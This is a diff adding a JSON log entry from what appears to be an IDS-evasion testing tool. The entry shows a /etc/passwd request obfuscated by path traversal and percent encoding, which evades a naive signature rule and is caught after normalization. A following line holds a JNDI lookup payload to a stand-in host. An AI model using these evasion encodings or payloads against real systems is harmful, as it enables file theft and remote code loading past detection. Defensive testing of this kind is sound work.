@@ -1,5 +1,133 @@
 [
   {
+    "timestamp": 1796743475.392,
+    "original_payload": "GET /etc/passwd HTTP/1.1",
+    "technique": "path_traversal_obf+http_encoding",
+    "techniques": [
+      "path_traversal_obf",
+      "http_encoding"
+    ],
+    "technique_meta": {
+      "name": "Chain (2): Path Dot-Segment Canonical Evasion -> HTTP / URL Percent Encoding",
+      "category": "chain",
+      "description": "Multi-layer chained evasion sequence.",
+      "mitre_id": "Multi-Stage",
+      "remediation_inspector": "multi-pass"
+    },
+    "evasion_chain": [
+      {
+        "technique": "path_traversal_obf",
+        "name": "Path Dot-Segment Canonical Evasion",
+        "output": "GET /./etc/assets/.././passwd HTTP/1.1"
+      },
+      {
+        "technique": "http_encoding",
+        "name": "HTTP / URL Percent Encoding",
+        "output": "%47E%54%20%2F.%2Fe%74c%2Fa%73s%65t%73%2F..%2F.%2Fp%61s%73w%64%20%48T%54P%2F1.1"
+      }
+    ],
+    "evaded_payload": "%47E%54%20%2F.%2Fe%74c%2Fa%73s%65t%73%2F..%2F.%2Fp%61s%73w%64%20%48T%54P%2F1.1",
+    "normalized_payload": "GET /etc/passwd HTTP/1.1",
+    "preprocessor_actions": [
+      "http_inspect: percent-decoded URL encoding (1 pass)",
+      "http_inspect: canonicalized relative path traversals"
+    ],
+    "preprocessor_trace": [
+      {
+        "pass": 1,
+        "inspector": "http_inspect",
+        "action": "percent-decoded URL encoding (1 pass)",
+        "before": "%47E%54%20%2F.%2Fe%74c%2Fa%73s%65t%73%2F..%2F.%2Fp%61s%73w%64%20%48T%54P%2F1.1",
+        "after": "GET /./etc/assets/.././passwd HTTP/1.1"
+      },
+      {
+        "pass": 1,
+        "inspector": "http_inspect",
+        "action": "canonicalized relative path traversals",
+        "before": "GET /./etc/assets/.././passwd HTTP/1.1",
+        "after": "GET /etc/passwd HTTP/1.1"
+      }
+    ],
+    "preprocessor_passes": 2,
+    "preprocessor_config": {
+      "enableStreamReassembly": true,
+      "enableHttpInspect": true,
+      "enableSqlNormalizer": true,
+      "enableShellDeobfuscator": true,
+      "enablePcreWildcard": true
+    },
+    "protocol": "http",
+    "baseline": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000001,
+          "msg": "SENSITIVE FILE ACCESS /etc/passwd",
+          "protocol": "any",
+          "content": [
+            "/etc/passwd"
+          ],
+          "pcre": null,
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "critical",
+          "custom": false,
+          "hits": 1,
+          "evidence": "matched content: /etc/passwd",
+          "matched_spans": [
+            {
+              "start": 4,
+              "end": 15,
+              "token": "/etc/passwd"
+            }
+          ]
+        }
+      ]
+    },
+    "after_evasion": {
+      "blocked": false,
+      "matches": []
+    },
+    "remediated": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000001,
+          "msg": "SENSITIVE FILE ACCESS /etc/passwd",
+          "protocol": "any",
+          "content": [
+            "/etc/passwd"
+          ],
+          "pcre": null,
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "critical",
+          "custom": false,
+          "hits": 2,
+          "evidence": "matched content: /etc/passwd",
+          "matched_spans": [
+            {
+              "start": 4,
+              "end": 15,
+              "token": "/etc/passwd"
+            }
+          ]
+        }
+      ]
+    },
+    "bypassed_detection": true,
+    "remediated_detection": true,
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION"
+  },
+  {
     "timestamp": 1796742040.032,
     "original_payload": "${jndi:ldap://evil.test/a}",
     "technique": "http_encoding",
